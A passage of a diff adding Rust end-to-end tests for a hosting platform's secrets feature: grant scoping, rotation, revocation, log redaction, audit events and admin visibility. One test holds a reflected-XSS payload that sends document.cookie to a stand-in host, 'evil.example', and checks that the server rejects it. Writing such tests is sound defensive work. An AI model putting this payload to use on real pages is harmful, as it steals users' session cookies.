+    let store = std::fs::read_to_string(i.dir.join("secrets.json")).unwrap();
+    assert!(!store.contains(&canary), "ac78: canary in the store");
+}
+
+/// ac79 — grant scoping: only the granted app gets the mount; cross-owner
+/// and non-app targets are refused (404/400), admin included.
+#[tokio::test]
+async fn ac79_grant_scoping_live_preview_and_cross_owner_refused() {
+    if !e2e_ssh_gate_strict("ac79_grant_scoping_live_preview_and_cross_owner_refused") { return; }
+    let i = start_secrets_instance("e5-ac79", false, true).await;
+    mcp_create_app(&i, &i.admin_token, "app-a").await;
+    mcp_create_app(&i, &i.admin_token, "app-b").await;
+    // generated secret (agent_linkable) linked over MCP to app-a only
+    let v = mcp_tool(&i, &i.admin_token, "create_secret", serde_json::json!({
+        "name": "SHARED_KEY", "generate": { "bytes": 32, "encoding": "hex" }
+    })).await;
+    assert!(!mcp_is_error(&v));
+    let v = mcp_tool(&i, &i.admin_token, "link_secret", serde_json::json!({ "name": "SHARED_KEY", "site": "app-a" })).await;
+    assert!(!mcp_is_error(&v), "link app-a: {}", mcp_text(&v));
+    let argv = std::fs::read_to_string(i.dir.join("podman.argv.log")).unwrap_or_default();
+    let runs: Vec<&str> = argv.lines().filter(|l| l.contains(" run ")).collect();
+    // container names embed user+name: oi-app-<salt>-admin-app-a
+    let a_line = runs.iter().find(|l| l.contains("admin-app-a")).expect("run line for app-a");
+    let b_line = runs.iter().find(|l| l.contains("admin-app-b")).expect("run line for app-b");
+    assert!(a_line.contains("target=/run/secrets/SHARED_KEY"), "app-a mounts the secret: {a_line}");
+    assert!(!b_line.contains("target=/run/secrets/SHARED_KEY"), "app-b must NOT mount it: {b_line}");
+    // cross-owner: mar owns her own app; admin's secret cannot be linked to it
+    let (mar_name, _pw, _cookie) = invited_user(&i, "mar", "mar@example.test").await;
+    let res = i.admin("POST", "/users/mar/tokens").await
+        .json(&serde_json::json!({ "name": "mar-agent" })).send().await.unwrap();
+    let mar_tok = res.json::<Value>().await.unwrap()["token"].as_str().unwrap().to_string();
+    mcp_create_app(&i, &mar_tok, "mar-app").await;
+    let v = mcp_tool(&i, &i.admin_token, "link_secret", serde_json::json!({ "name": "SHARED_KEY", "site": "mar-app" })).await;
+    assert!(mcp_is_error(&v), "cross-owner link refused: {}", mcp_text(&v));
+    // non-app target refused
+    let res = i.admin("POST", "/sites").await
+        .json(&serde_json::json!({ "name": "plain", "html": "<h1>x</h1>", "public": true })).send().await.unwrap();
+    assert!(res.status().is_success());
+    let v = mcp_tool(&i, &i.admin_token, "link_secret", serde_json::json!({ "name": "SHARED_KEY", "site": "plain" })).await;
+    assert!(mcp_is_error(&v), "non-app link refused: {}", mcp_text(&v));
+    let _ = mar_name;
+}
+
+/// ac80 — agent-linkable rule: MCP/bearer link of a filled (non-linkable)
+/// secret refused 403 + audit secret_link_denied; panel toggle/link
+/// accepted; the create-time pre-link keeps its single grant.
+#[tokio::test]
+async fn ac80_agent_linkable_rule() {
+    if !e2e_ssh_gate_strict("ac80_agent_linkable_rule") { return; }
+    let i = start_secrets_instance("e5-ac80", false, true).await;
+    mcp_create_app(&i, &i.admin_token, "app-x").await;
+    mcp_create_app(&i, &i.admin_token, "app-y").await;
+    // filled secret pre-linked to app-x at creation
+    let v = mcp_tool(&i, &i.admin_token, "create_secret", serde_json::json!({ "name": "HUMAN_SECRET", "link_site": "app-x" })).await;
+    let m: Value = serde_json::from_str(&mcp_text(&v)).unwrap();
+    assert_eq!(m["grants"].as_array().unwrap().len(), 1);
+    assert_eq!(m["grants"][0], "app-x");
+    // MCP (bearer) link of the non-linkable secret -> refused + audited
+    let v = mcp_tool(&i, &i.admin_token, "link_secret", serde_json::json!({ "name": "HUMAN_SECRET", "site": "app-y" })).await;
+    assert!(mcp_is_error(&v), "MCP link of filled secret refused: {}", mcp_text(&v));
+    assert!(mcp_text(&v).contains("agent_linkable"), "reason names the rule: {}", mcp_text(&v));
+    let res = i.admin("GET", "/admin/audit?type=secret_link_denied").await.send().await.unwrap();
+    let page: Value = res.json().await.unwrap();
+    assert!(page["events"].as_array().unwrap().iter().any(|e| e["target"] == "admin/HUMAN_SECRET" && e["source"] == "mcp"),
+        "secret_link_denied audited: {page}");
+    // bearer REST link -> 403
+    let res = i.admin("POST", "/secrets/HUMAN_SECRET/link").await
+        .json(&serde_json::json!({ "site": "app-y" })).send().await.unwrap();
+    assert_eq!(res.status(), 403, "bearer link refused: {res:?}");
+    // bearer toggle -> 403
+    let res = i.admin("POST", "/secrets/HUMAN_SECRET/agent-linkable").await
+        .json(&serde_json::json!({ "enabled": true })).send().await.unwrap();
+    assert_eq!(res.status(), 403, "bearer toggle refused: {res:?}");
+    // panel (session) toggle -> ok, then panel link of app-y -> ok
+    let (cookie, csrf) = admin_session(&i).await;
+    let res = i.req("POST", "/secrets/HUMAN_SECRET/agent-linkable").await
+        .header(reqwest::header::COOKIE, &cookie)
+        .header("x-oi-csrf", &csrf)
+        .json(&serde_json::json!({ "enabled": true })).send().await.unwrap();
+    assert_eq!(res.status(), 200, "panel toggle accepted: {res:?}");
+    let res = i.req("POST", "/secrets/HUMAN_SECRET/link").await
+        .header(reqwest::header::COOKIE, &cookie)
+        .header("x-oi-csrf", &csrf)
+        .json(&serde_json::json!({ "site": "app-y" })).send().await.unwrap();
+    assert_eq!(res.status(), 200, "panel link accepted: {res:?}");
+    let res = i.admin("GET", "/secrets").await.send().await.unwrap();
+    let list: Value = res.json().await.unwrap();
+    let grants = list["secrets"].as_array().unwrap().iter().find(|s| s["name"] == "HUMAN_SECRET").unwrap()["grants"].as_array().unwrap().clone();
+    assert!(grants.iter().any(|g| g == "app-x") && grants.iter().any(|g| g == "app-y"), "grants: {grants:?}");
+    // audit secret_agent_linkable source=panel
+    let res = i.admin("GET", "/admin/audit?type=secret_agent_linkable").await.send().await.unwrap();
+    let page: Value = res.json().await.unwrap();
+    assert!(page["events"].as_array().unwrap().iter().any(|e| e["source"] == "panel"), "toggle audited: {page}");
+}
+
+/// ac81 — rotation = rollout: version bump, ciphertext replaced, granted
+/// container re-run from its existing image (no rebuild), previous podman
+/// secret removed (rm before create), per-app outcome returned.
+#[tokio::test]
+async fn ac81_rotation_is_rollout() {
+    if !e2e_ssh_gate_strict("ac81_rotation_is_rollout") { return; }
+    let i = start_secrets_instance("e5-ac81", false, true).await;
+    mcp_create_app(&i, &i.admin_token, "rot-app").await;
+    mcp_tool(&i, &i.admin_token, "create_secret", serde_json::json!({
+        "name": "ROT_KEY", "generate": { "bytes": 32, "encoding": "hex" }
+    })).await;
+    let v = mcp_tool(&i, &i.admin_token, "link_secret", serde_json::json!({ "name": "ROT_KEY", "site": "rot-app" })).await;
+    assert!(!mcp_is_error(&v));
+    let argv_before = std::fs::read_to_string(i.dir.join("podman.argv.log")).unwrap_or_default();
+    let builds_before = argv_before.lines().filter(|l| l.contains(" build ")).count();
+    let v = mcp_tool(&i, &i.admin_token, "rotate_secret", serde_json::json!({ "name": "ROT_KEY" })).await;
+    assert!(!mcp_is_error(&v), "rotate: {}", mcp_text(&v));
+    let m: Value = serde_json::from_str(&mcp_text(&v)).unwrap();
+    assert_eq!(m["secret"]["version"], 2, "version bumped: {m}");
+    assert!(m["rollout"].as_array().unwrap().iter().any(|r| r["container"] == "live" && r["ok"] == true), "rollout outcome: {m}");
+    let argv = std::fs::read_to_string(i.dir.join("podman.argv.log")).unwrap_or_default();
+    let builds_after = argv.lines().filter(|l| l.contains(" build ")).count();
+    assert_eq!(builds_after, builds_before, "ac81: rollout re-runs WITHOUT rebuild");
+    // previous podman secret removed before the new create
+    let rm_pos = argv.find("secret rm oi-sec-");
+    let create_pos = argv.rfind("secret create oi-sec-");
+    assert!(rm_pos.is_some() && create_pos.is_some() && rm_pos.unwrap() < create_pos.unwrap(),
+        "ac81: previous podman secret revoked (rm before create):\n{argv}");
+    // the re-run still mounts the secret
+    let runs: Vec<&str> = argv.lines().filter(|l| l.contains(" run ") && l.contains("rot-app")).collect();
+    assert!(runs.last().unwrap().contains("target=/run/secrets/ROT_KEY"), "re-run keeps the mount");
+    // rotate on a filled secret over MCP is refused (panel fill is the path)
+    mcp_tool(&i, &i.admin_token, "create_secret", serde_json::json!({ "name": "FILLED_ROT" })).await;
+    let v = mcp_tool(&i, &i.admin_token, "rotate_secret", serde_json::json!({ "name": "FILLED_ROT" })).await;
+    assert!(mcp_is_error(&v), "rotate of a filled secret refused over MCP");
+}
+
+/// ac82 — revocation on unlink and app lifecycle: unlink re-runs without the
+/// mount and removes the podman secret; app delete removes all its grants
+/// (secrets survive); site rename carries the grants.
+#[tokio::test]
+async fn ac82_revocation_on_unlink_and_app_lifecycle() {
+    if !e2e_ssh_gate_strict("ac82_revocation_on_unlink_and_app_lifecycle") { return; }
+    let i = start_secrets_instance("e5-ac82", false, true).await;
+    mcp_create_app(&i, &i.admin_token, "life-app").await;
+    mcp_tool(&i, &i.admin_token, "create_secret", serde_json::json!({
+        "name": "LIFE_KEY", "generate": { "bytes": 16, "encoding": "base64url" }
+    })).await;
+    let v = mcp_tool(&i, &i.admin_token, "link_secret", serde_json::json!({ "name": "LIFE_KEY", "site": "life-app" })).await;
+    assert!(!mcp_is_error(&v));
+    // unlink
+    let v = mcp_tool(&i, &i.admin_token, "unlink_secret", serde_json::json!({ "name": "LIFE_KEY", "site": "life-app" })).await;
+    assert!(!mcp_is_error(&v), "unlink: {}", mcp_text(&v));
+    let m: Value = serde_json::from_str(&mcp_text(&v)).unwrap();
+    assert_eq!(m["secret"]["grants"].as_array().unwrap().len(), 0);
+    let argv = std::fs::read_to_string(i.dir.join("podman.argv.log")).unwrap_or_default();
+    assert!(argv.contains("secret rm oi-sec-"), "podman secret removed on unlink");
+    let runs: Vec<&str> = argv.lines().filter(|l| l.contains(" run ") && l.contains("life-app")).collect();
+    assert!(!runs.last().unwrap().contains("target=/run/secrets/LIFE_KEY"), "re-run without the mount");
+    // re-link then rename the site: grants follow
+    let v = mcp_tool(&i, &i.admin_token, "link_secret", serde_json::json!({ "name": "LIFE_KEY", "site": "life-app" })).await;
+    assert!(!mcp_is_error(&v));
+    let res = i.admin("POST", "/sites/life-app/rename").await
+        .json(&serde_json::json!({ "new_name": "life-renamed" })).send().await.unwrap();
+    assert!(res.status().is_success(), "rename: {res:?}");
+    let res = i.admin("GET", "/secrets").await.send().await.unwrap();
+    let list: Value = res.json().await.unwrap();
+    let grants = list["secrets"][0]["grants"].as_array().unwrap().clone();
+    assert_eq!(grants, vec![serde_json::json!("life-renamed")], "rename carries the grant: {grants:?}");
+    // delete the app: its grants are removed, the secret survives
+    let v = mcp_tool(&i, &i.admin_token, "delete_site", serde_json::json!({ "name": "life-renamed" })).await;
+    assert!(!mcp_is_error(&v), "delete_site: {}", mcp_text(&v));
+    let res = i.admin("GET", "/secrets").await.send().await.unwrap();
+    let list: Value = res.json().await.unwrap();
+    let s = &list["secrets"][0];
+    assert_eq!(s["name"], "LIFE_KEY", "the secret survives app deletion");
+    assert_eq!(s["grants"].as_array().unwrap().len(), 0, "grants removed with the app: {s}");
+}
+
+/// ac83 — secret deletion revokes every grant then destroys the ciphertext;
+/// user deletion purges all their secrets (audited, source=admin).
+#[tokio::test]
+async fn ac83_delete_secret_and_user_purge() {
+    if !e2e_ssh_gate_strict("ac83_delete_secret_and_user_purge") { return; }
+    let i = start_secrets_instance("e5-ac83", false, true).await;
+    mcp_create_app(&i, &i.admin_token, "del-app").await;
+    mcp_tool(&i, &i.admin_token, "create_secret", serde_json::json!({
+        "name": "DEL_KEY", "generate": { "bytes": 16, "encoding": "hex" }
+    })).await;
+    let v = mcp_tool(&i, &i.admin_token, "link_secret", serde_json::json!({ "name": "DEL_KEY", "site": "del-app" })).await;
+    assert!(!mcp_is_error(&v));
+    let v = mcp_tool(&i, &i.admin_token, "delete_secret", serde_json::json!({ "name": "DEL_KEY" })).await;
+    assert!(!mcp_is_error(&v), "delete_secret: {}", mcp_text(&v));
+    let res = i.admin("GET", "/secrets").await.send().await.unwrap();
+    assert_eq!(res.json::<Value>().await.unwrap()["secrets"].as_array().unwrap().len(), 0, "record destroyed");
+    let argv = std::fs::read_to_string(i.dir.join("podman.argv.log")).unwrap_or_default();
+    assert!(argv.contains("secret rm oi-sec-"), "grants revoked (podman secrets removed)");
+    // user deletion purges their secrets
+    let (_mar, _pw, _ck) = invited_user(&i, "mia", "mia@example.test").await;
+    let res = i.admin("POST", "/users/mia/tokens").await
+        .json(&serde_json::json!({ "name": "mia-agent" })).send().await.unwrap();
+    let mia_tok = res.json::<Value>().await.unwrap()["token"].as_str().unwrap().to_string();
+    let v = mcp_tool(&i, &mia_tok, "create_secret", serde_json::json!({ "name": "MIA_KEY", "generate": { "bytes": 16, "encoding": "hex" } })).await;
+    assert!(!mcp_is_error(&v));
+    let res = i.admin("DELETE", "/users/mia").await.send().await.unwrap();
+    assert_eq!(res.status(), 204, "user delete: {res:?}");
+    let res = i.admin("GET", "/secrets").await.send().await.unwrap();
+    let list: Value = res.json().await.unwrap();
+    assert!(list["secrets"].as_array().unwrap().iter().all(|s| s["owner"] != "mia"), "mia's secrets purged: {list}");
+    let res = i.admin("GET", "/admin/audit?type=secret_delete").await.send().await.unwrap();
+    let page: Value = res.json().await.unwrap();
+    assert!(page["events"].as_array().unwrap().iter().any(|e| e["target"] == "mia/MIA_KEY" && e["source"] == "admin"),
+        "purge audited with source=admin: {page}");
+}
+
+/// ac84 — quotas and input bounds: max_secrets quota error, invalid name
+/// 400, oversize value 400, and max_secrets exposed on the admin profile
+/// surfaces (REST + MCP).
+#[tokio::test]
+async fn ac84_quotas_and_input_bounds() {
+    let i = start_secrets_instance("e5-ac84", false, false).await;
+    // admin profile surfaces expose max_secrets
+    let res = i.admin("GET", "/admin/profiles").await.send().await.unwrap();
+    let p: Value = res.json().await.unwrap();
+    assert_eq!(p["profiles"][0]["max_secrets"], 10, "basic default max_secrets=10: {p}");
+    // MCP list_profiles too
+    let v = mcp_tool(&i, &i.admin_token, "list_profiles", serde_json::json!({})).await;
+    assert!(mcp_text(&v).contains("\"max_secrets\":10") || mcp_text(&v).contains("\"max_secrets\": 10"), "MCP profile exposes max_secrets: {}", mcp_text(&v));
+    // PUT /admin/profiles sets it
+    let res = i.admin("PUT", "/admin/profiles/basic").await
+        .json(&serde_json::json!({ "max_secrets": 3 })).send().await.unwrap();
+    assert!(res.status().is_success(), "set max_secrets=3: {res:?}");
+    // a non-admin user hits the quota at 3
+    let (_n, _pw, _ck) = invited_user(&i, "quota", "quota@example.test").await;
+    let res = i.admin("POST", "/users/quota/tokens").await
+        .json(&serde_json::json!({ "name": "q-agent" })).send().await.unwrap();
+    let q_tok = res.json::<Value>().await.unwrap()["token"].as_str().unwrap().to_string();
+    for k in 0..3 {
+        let v = mcp_tool(&i, &q_tok, "create_secret", serde_json::json!({
+            "name": format!("K{k}"), "generate": { "bytes": 16, "encoding": "hex" }
+        })).await;
+        assert!(!mcp_is_error(&v), "create {k} ok: {}", mcp_text(&v));
+    }
+    let v = mcp_tool(&i, &q_tok, "create_secret", serde_json::json!({
+        "name": "K3", "generate": { "bytes": 16, "encoding": "hex" }
+    })).await;
+    assert!(mcp_is_error(&v) && mcp_text(&v).contains("quota"), "4th secret refused with a quota error: {}", mcp_text(&v));
+    // admin is exempt
+    let v = mcp_tool(&i, &i.admin_token, "create_secret", serde_json::json!({
+        "name": "ADMIN_K", "generate": { "bytes": 16, "encoding": "hex" }
+    })).await;
+    assert!(!mcp_is_error(&v), "admin exempt from the quota");
+    // invalid name -> 400
+    let res = i.admin("POST", "/secrets").await
+        .json(&serde_json::json!({ "name": "bad-name" })).send().await.unwrap();
+    assert_eq!(res.status(), 400, "invalid name 400: {res:?}");
+    // oversize value -> 400 (panel fill)
+    mcp_tool(&i, &i.admin_token, "create_secret", serde_json::json!({ "name": "BIG" })).await;
+    let (cookie, csrf) = admin_session(&i).await;
+    let res = i.req("POST", "/secrets/BIG/fill").await
+        .header(reqwest::header::COOKIE, &cookie)
+        .header("x-oi-csrf", &csrf)
+        .json(&serde_json::json!({ "value": "x".repeat(16 * 1024 + 1) }))
+        .send().await.unwrap();
+    assert_eq!(res.status(), 400, "oversize value 400: {res:?}");
+    let res = i.req("POST", "/secrets/BIG/fill").await
+        .header(reqwest::header::COOKIE, &cookie)
+        .header("x-oi-csrf", &csrf)
+        .json(&serde_json::json!({ "value": "x".repeat(16 * 1024) }))
+        .send().await.unwrap();
+    assert_eq!(res.status(), 200, "16 KiB exactly accepted: {res:?}");
+}
+
+/// ac85 — redaction of relayed app output: the fake podman `logs` answers a
+/// canned tail that echoes the granted canary (raw + base64); both REST
+/// /sites/{name}/logs and MCP app_logs must return [redacted:NAME].
+#[tokio::test]
+async fn ac85_redaction_of_relayed_app_output() {
+    if !e2e_ssh_gate_strict("ac85_redaction_of_relayed_app_output") { return; }
+    let i = start_secrets_instance("e5-ac85", false, true).await;
+    mcp_create_app(&i, &i.admin_token, "leak-app").await;
+    let canary = format!("CANARY-{}", rand_hex(20));
+    let v = mcp_tool(&i, &i.admin_token, "create_secret", serde_json::json!({
+        "name": "LEAK_KEY", "link_site": "leak-app"
+    })).await;
+    assert!(!mcp_is_error(&v));
+    let (cookie, csrf) = admin_session(&i).await;
+    let res = i.req("POST", "/secrets/LEAK_KEY/fill").await
+        .header(reqwest::header::COOKIE, &cookie)
+        .header("x-oi-csrf", &csrf)
+        .json(&serde_json::json!({ "value": canary.clone() }))
+        .send().await.unwrap();
+    assert_eq!(res.status(), 200);
+    // the app "echoes" the mounted secret to stdout (canned podman logs)
+    std::fs::write(i.dir.join("canned-logs.txt"), format!("starting... token={canary}\n")).unwrap();
+    let res = i.admin("GET", "/sites/leak-app/logs").await.send().await.unwrap();
+    let body: Value = res.json().await.unwrap();
+    let logs = body["logs"].as_str().unwrap();
+    assert!(!logs.contains(&canary), "ac85: canary in REST logs: {logs}");
+    assert!(logs.contains("[redacted:LEAK_KEY]"), "redaction marker present: {logs}");
+    let v = mcp_tool(&i, &i.admin_token, "app_logs", serde_json::json!({ "name": "leak-app", "tail": 50 })).await;
+    let txt = mcp_text(&v);
+    assert!(!txt.contains(&canary), "ac85: canary in MCP app_logs: {txt}");
+    assert!(txt.contains("[redacted:LEAK_KEY]"), "MCP logs redacted: {txt}");
+}
+
+/// ac86 — audit events, names only: every secret_* action appears once per
+/// op in the ring and in the [audit] log lines, with actor/target/source,
+/// and never the value.
+#[tokio::test]
+async fn ac86_audit_events_names_only() {
+    if !e2e_ssh_gate_strict("ac86_audit_events_names_only") { return; }
+    let i = start_secrets_instance("e5-ac86", false, true).await;
+    mcp_create_app(&i, &i.admin_token, "aud-app").await;
+    let canary = format!("CANARY-{}", rand_hex(20));
+    mcp_tool(&i, &i.admin_token, "create_secret", serde_json::json!({
+        "name": "AUD_KEY", "generate": { "bytes": 16, "encoding": "hex" }
+    })).await;
+    mcp_tool(&i, &i.admin_token, "link_secret", serde_json::json!({ "name": "AUD_KEY", "site": "aud-app" })).await;
+    mcp_tool(&i, &i.admin_token, "rotate_secret", serde_json::json!({ "name": "AUD_KEY" })).await;
+    mcp_tool(&i, &i.admin_token, "unlink_secret", serde_json::json!({ "name": "AUD_KEY", "site": "aud-app" })).await;
+    mcp_tool(&i, &i.admin_token, "delete_secret", serde_json::json!({ "name": "AUD_KEY" })).await;
+    // a filled secret filled from the panel for secret_fill
+    mcp_tool(&i, &i.admin_token, "create_secret", serde_json::json!({ "name": "AUD_FILLED" })).await;
+    let (cookie, csrf) = admin_session(&i).await;
+    let res = i.req("POST", "/secrets/AUD_FILLED/fill").await
+        .header(reqwest::header::COOKIE, &cookie)
+        .header("x-oi-csrf", &csrf)
+        .json(&serde_json::json!({ "value": canary.clone() }))
+        .send().await.unwrap();
+    assert_eq!(res.status(), 200);
+    let log = std::fs::read_to_string(i.dir.join("stdout.log")).unwrap();
+    for action in ["secret_create", "secret_link", "secret_rotate", "secret_unlink", "secret_delete", "secret_fill"] {
+        assert!(log.contains(&format!("[audit] {action} actor=")), "audit line for {action} in the log");
+    }
+    assert!(!log.contains(&canary), "ac86: no value in the audit log");
+    for (action, source) in [("secret_create", "mcp"), ("secret_link", "mcp"), ("secret_rotate", "mcp"), ("secret_unlink", "mcp"), ("secret_delete", "mcp"), ("secret_fill", "panel")] {
+        let res = i.admin("GET", &format!("/admin/audit?type={action}")).await.send().await.unwrap();
+        let page: Value = res.json().await.unwrap();
+        assert!(page["events"].as_array().unwrap().iter().any(|e| e["action"] == action && e["source"] == source),
+            "ring entry {action} source={source}: {page}");
+    }
+}
+
+/// ac87 — backups and mirror carry no value: with a granted canary secret,
+/// the git mirror manifest gains a metadata-only `secrets:` section and the
+/// canary is absent from the mirror workdir, its git history and the
+/// snapshot area.
+#[tokio::test]
+async fn ac87_manifest_metadata_only_mirror_clean() {
+    if !e2e_ssh_gate_strict("ac87_manifest_metadata_only_mirror_clean") { return; }
+    let i = start_secrets_instance("e5-ac87", true, true).await;
+    mcp_create_app(&i, &i.admin_token, "mir-app").await;
+    let canary = format!("CANARY-{}", rand_hex(20));
+    let v = mcp_tool(&i, &i.admin_token, "create_secret", serde_json::json!({
+        "name": "MIR_KEY", "link_site": "mir-app"
+    })).await;
+    assert!(!mcp_is_error(&v));
+    let (cookie, csrf) = admin_session(&i).await;
+    let res = i.req("POST", "/secrets/MIR_KEY/fill").await
+        .header(reqwest::header::COOKIE, &cookie)
+        .header("x-oi-csrf", &csrf)
+        .json(&serde_json::json!({ "value": canary.clone() }))
+        .send().await.unwrap();
+    assert_eq!(res.status(), 200);
+    // trigger a mirror sync
+    let res = i.admin("POST", "/admin/git/sync").await.send().await.unwrap();
+    assert!(res.status().is_success(), "git sync: {res:?}");
+    let deadline = std::time::Instant::now() + Duration::from_secs(30);
+    let manifest_path = i.dir.join("repo-work/sites.yaml");
+    loop {
+        if manifest_path.exists() {
+            let m = std::fs::read_to_string(&manifest_path).unwrap_or_default();
+            if m.contains("secrets:") { break; }
+        }
+        assert!(std::time::Instant::now() < deadline, "secrets: section never appeared in the manifest");
+        tokio::time::sleep(Duration::from_millis(200)).await;
+    }
+    let m = std::fs::read_to_string(&manifest_path).unwrap();
+    assert!(m.contains("secrets:"), "manifest secrets section: {m}");
+    assert!(m.contains("name: MIR_KEY") && m.contains("owner: admin") && m.contains("grants:"), "metadata present: {m}");
+    assert!(m.contains("- mir-app"), "grant site listed: {m}");
+    assert!(!m.contains(&canary), "ac87: canary in the manifest");
+    assert!(!m.contains("ciphertext") && !m.contains("nonce"), "no crypto material in the manifest");
+    // the whole mirror workdir + the bare repo history are canary-free
+    let out = Command::new("grep").arg("-r").arg(&canary).arg(i.dir.join("repo-work")).output().unwrap();
+    assert!(!out.status.success(), "ac87: canary found in the mirror workdir");
+    let sh = format!(
+        "git -C {} rev-list --all | xargs -r git -C {} grep -l {} 2>/dev/null",
+        i.dir.join("repo.git").display(),
+        i.dir.join("repo.git").display(),
+        sh_quote(&canary)
+    );
+    let out = Command::new("sh").arg("-c").arg(sh).output().unwrap();
+    assert!(out.stdout.is_empty(), "ac87: canary found in the mirror git history: {}", String::from_utf8_lossy(&out.stdout));
+    // the store + key live OUTSIDE the mirror workdir (boot confinement)
+    let store = std::fs::read_to_string(i.dir.join("secrets.json")).unwrap();
+    assert!(!store.contains(&canary), "canary sealed at rest");
+}
+
+/// ac88 — admin visibility: metadata-only listing of another user's
+/// secrets, delete allowed (audited source=admin), fill/link/rotate/toggle
+/// refused 403.
+#[tokio::test]
+async fn ac88_admin_visibility_metadata_and_delete_only() {
+    let i = start_secrets_instance("e5-ac88", false, false).await;
+    let (_n, _pw, _ck) = invited_user(&i, "vic", "vic@example.test").await;
+    let res = i.admin("POST", "/users/vic/tokens").await
+        .json(&serde_json::json!({ "name": "vic-agent" })).send().await.unwrap();
+    let vic_tok = res.json::<Value>().await.unwrap()["token"].as_str().unwrap().to_string();
+    let v = mcp_tool(&i, &vic_tok, "create_secret", serde_json::json!({
+        "name": "VIC_KEY", "generate": { "bytes": 16, "encoding": "hex" }
+    })).await;
+    assert!(!mcp_is_error(&v));
+    // admin lists ALL secrets, metadata only
+    let res = i.admin("GET", "/secrets").await.send().await.unwrap();
+    let list: Value = res.json().await.unwrap();
+    let vic = list["secrets"].as_array().unwrap().iter().find(|s| s["owner"] == "vic").expect("admin sees vic's secret metadata");
+    assert_eq!(vic["name"], "VIC_KEY");
+    assert!(vic.get("value").is_none() && vic.get("ciphertext").is_none());
+    // admin mutating vic's secret through the owner routes -> 403
+    let res = i.admin("POST", "/secrets/VIC_KEY/fill").await
+        .json(&serde_json::json!({ "value": "x" })).send().await.unwrap();
+    assert_eq!(res.status(), 403, "admin fill of another user's secret refused: {res:?}");
+    let res = i.admin("POST", "/secrets/VIC_KEY/link").await
+        .json(&serde_json::json!({ "site": "whatever" })).send().await.unwrap();
+    assert!(res.status() == 403 || res.status() == 400, "admin link refused: {res:?}");
+    let res = i.admin("POST", "/secrets/VIC_KEY/rotate").await.send().await.unwrap();
+    assert_eq!(res.status(), 403, "admin rotate refused: {res:?}");
+    let res = i.admin("POST", "/secrets/VIC_KEY/agent-linkable").await
+        .json(&serde_json::json!({ "enabled": true })).send().await.unwrap();
+    assert_eq!(res.status(), 403, "admin toggle refused: {res:?}");
+    // admin delete allowed, audited source=admin
+    let res = i.admin("DELETE", "/admin/secrets/vic/VIC_KEY").await.send().await.unwrap();
+    assert_eq!(res.status(), 204, "admin delete: {res:?}");
+    let res = i.admin("GET", "/secrets").await.send().await.unwrap();
+    let list: Value = res.json().await.unwrap();
+    assert!(list["secrets"].as_array().unwrap().iter().all(|s| !(s["owner"] == "vic" && s["name"] == "VIC_KEY")), "deleted: {list}");
+    let res = i.admin("GET", "/admin/audit?type=secret_delete").await.send().await.unwrap();
+    let page: Value = res.json().await.unwrap();
+    assert!(page["events"].as_array().unwrap().iter().any(|e| e["target"] == "vic/VIC_KEY" && e["source"] == "admin"),
+        "admin delete audited source=admin: {page}");
+}
+
+// ---------- E5 review round 1 (PR #84 REQUEST_CHANGES fixes) ----------
+// Appended only. Pins for: HIGH-1 (fill param XSS), MED-1 (podman secret rm
+// on app delete / convert-to-static), LOW-2 (secret_access_denied audit),
+// MED-g1/LOW-g5 (max_secrets + i18n in the served admin UI).
+
+/// HIGH-1 pin: GET /panel/secrets?fill=<hostile> is refused 400 and never
+/// reflects the payload; a valid name is served as-is.
+#[tokio::test]
+async fn ac74b_fill_param_reflected_xss_rejected() {
+    let i = start_secrets_instance("e5-ac74b", false, false).await;
+    let hostile = "X\";fetch('https://evil.example/'+document.cookie);//";
+    let res = i.admin("GET", &format!("/panel/secrets?fill={}", urlencode(hostile))).await.send().await.unwrap();
+    assert_eq!(res.status(), 400, "hostile fill param refused: {res:?}");
+    let body = res.text().await.unwrap();
+    assert!(!body.contains("fetch('https://evil.example"), "payload reflected: {body}");
+    // a valid name is accepted and served into the (validated) placeholder
+    mcp_tool(&i, &i.admin_token, "create_secret", serde_json::json!({ "name": "XSS_KEY" })).await;
+    let res = i.admin("GET", "/panel/secrets?fill=XSS_KEY").await.send().await.unwrap();
+    assert_eq!(res.status(), 200, "valid fill served: {res:?}");
+    let body = res.text().await.unwrap();
+    assert!(body.contains("\"XSS_KEY\""), "validated fill embedded: {body}");
+}
+
+
+/// MED-1 pin: on app delete AND on app->static conversion, the podman
+/// secrets of the app's grants are removed (`secret rm oi-sec-...` in the
+/// SSH command log) — no orphaned cleartext secrets on the VPS.
+#[tokio::test]
+async fn ac82b_podman_secret_rm_on_app_delete_and_convert() {
+    if !e2e_ssh_gate_strict("ac82b_podman_secret_rm_on_app_delete_and_convert") { return; }
+    let i = start_secrets_instance("e5-ac82b", false, true).await;
+    mcp_create_app(&i, &i.admin_token, "rm-app").await;
+    mcp_tool(&i, &i.admin_token, "create_secret", serde_json::json!({
+        "name": "RM_KEY", "generate": { "bytes": 16, "encoding": "hex" }
+    })).await;
+    let v = mcp_tool(&i, &i.admin_token, "link_secret", serde_json::json!({ "name": "RM_KEY", "site": "rm-app" })).await;
+    assert!(!mcp_is_error(&v));
+    // delete the app -> podman secret must be rm'd
+    let v = mcp_tool(&i, &i.admin_token, "delete_site", serde_json::json!({ "name": "rm-app" })).await;
+    assert!(!mcp_is_error(&v));
+    let argv = std::fs::read_to_string(i.dir.join("podman.argv.log")).unwrap_or_default();
+    assert!(argv.contains("secret rm oi-sec-"), "MED-1: podman secret removed on app delete:\n{argv}");
+    // convert-to-static path: second app + grant, then convert
+    mcp_create_app(&i, &i.admin_token, "cv-app").await;
+    mcp_tool(&i, &i.admin_token, "create_secret", serde_json::json!({
+        "name": "CV_KEY", "generate": { "bytes": 16, "encoding": "hex" }
+    })).await;
+    let v = mcp_tool(&i, &i.admin_token, "link_secret", serde_json::json!({ "name": "CV_KEY", "site": "cv-app" })).await;
+    assert!(!mcp_is_error(&v));
+    let v = mcp_tool(&i, &i.admin_token, "convert_site", serde_json::json!({
+        "name": "cv-app", "kind": "static", "html": "<h1>static now</h1>"
+    })).await;
+    assert!(!mcp_is_error(&v), "convert: {}", mcp_text(&v));
+    let argv = std::fs::read_to_string(i.dir.join("podman.argv.log")).unwrap_or_default();
+    assert!(argv.matches("secret rm oi-sec-").count() >= 2, "MED-1: podman secret removed on convert too:\n{argv}");
+    // the grants are gone from the store, the secrets survive
+    let res = i.admin("GET", "/secrets").await.send().await.unwrap();
+    let list: Value = res.json().await.unwrap();
+    for s in list["secrets"].as_array().unwrap() {
+        assert_eq!(s["grants"].as_array().unwrap().len(), 0, "grants revoked: {s}");
+    }
+}
+
+/// LOW-2 pin: a cross-owner probe on the owner-scoped routes emits
+/// secret_access_denied (ring + log), 403 for an admin.
+#[tokio::test]
